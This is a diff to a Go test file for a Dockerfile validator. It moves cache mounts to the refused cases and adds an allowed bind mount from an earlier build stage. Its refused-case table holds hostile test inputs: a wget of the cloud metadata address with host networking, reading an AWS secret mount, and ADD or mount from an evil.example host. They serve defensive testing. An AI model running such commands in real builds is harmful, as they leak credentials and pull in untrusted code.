@@ -17,13 +17,14 @@ func TestCheckAllowsOrdinaryDockerfiles(t *testing.T) {
 	ok := map[string]string{
 		"single stage": "FROM " + python + "\nWORKDIR /srv\nCOPY app.py .\nUSER 65532\nENTRYPOINT [\"python\", \"/srv/app.py\"]\n",
 		"multi stage": "# build then copy\nFROM " + golang + " AS build\nWORKDIR /src\nCOPY . .\n" +
-			"RUN --mount=type=cache,target=/root/.cache CGO_ENABLED=0 go build -o /app .\n" +
+			"RUN --mount=type=tmpfs,target=/tmp CGO_ENABLED=0 go build -o /app .\n" +
 			"FROM scratch\nCOPY --from=build /app /app\nCOPY --from=0 /etc/passwd /etc/passwd\nENTRYPOINT [\"/app\"]\n",
-		"stage used as a base":        "FROM " + python + " AS base\nRUN true\nFROM base\nCOPY app.py .\n",
-		"lower-case keywords":         "from " + python + "\nrun true\n",
-		"comment that looks like one": "FROM " + python + "\n# syntax=this is only a comment after the first instruction\nRUN true\n",
-		"continued RUN":               "FROM " + python + "\nRUN echo one && \\\n    # a comment in the middle\n    echo two\n",
-		"local ADD":                   "FROM " + python + "\nADD vendor.tar.gz /opt/\n",
+		"bind mount from an earlier stage": "FROM " + python + " AS deps\nRUN true\nFROM " + python + "\nRUN --mount=type=bind,from=deps,source=/usr,target=/mnt true\n",
+		"stage used as a base":             "FROM " + python + " AS base\nRUN true\nFROM base\nCOPY app.py .\n",
+		"lower-case keywords":              "from " + python + "\nrun true\n",
+		"comment that looks like one":      "FROM " + python + "\n# syntax=this is only a comment after the first instruction\nRUN true\n",
+		"continued RUN":                    "FROM " + python + "\nRUN echo one && \\\n    # a comment in the middle\n    echo two\n",
+		"local ADD":                        "FROM " + python + "\nADD vendor.tar.gz /opt/\n",
 	}
 	for name, content := range ok {
 		if err := Check([]byte(content), bases); err != nil {
@@ -52,6 +53,8 @@ func TestCheckRefusesWhatReachesOutsideTheBuild(t *testing.T) {
 		"RUN with host networking":                {"FROM " + python + "\nRUN --network=host wget http://169.254.169.254/\n", "--network=host"},
 		"RUN with relaxed security":               {"FROM " + python + "\nRUN --security=insecure true\n", "--security=insecure"},
 		"RUN with a secret mount":                 {"FROM " + python + "\nRUN --mount=type=secret,id=aws cat /run/secrets/aws\n", `mount type "secret"`},
+		"RUN with a cache mount":                  {"FROM " + python + "\nRUN --mount=type=cache,target=/root/.cache pip install -r requirements.txt\n", `mount type "cache" keeps files from one build`},
+		"RUN with a cache mount in upper case":    {"FROM " + python + "\nRUN --mount=TYPE=Cache,target=/root/.cache true\n", `mount type "cache"`},
 		"RUN with an ssh mount":                   {"FROM " + python + "\nRUN --mount=type=ssh git clone git@github.com:x/y\n", `mount type "ssh"`},
 		"RUN with a mount from another image":     {"FROM " + python + "\nRUN --mount=type=bind,from=evil.example/x,target=/x true\n", "from outside this build"},
 		"ONBUILD hiding an ADD":                   {"FROM " + python + "\nONBUILD ADD https://evil.example/x /x\n", "from the network"},
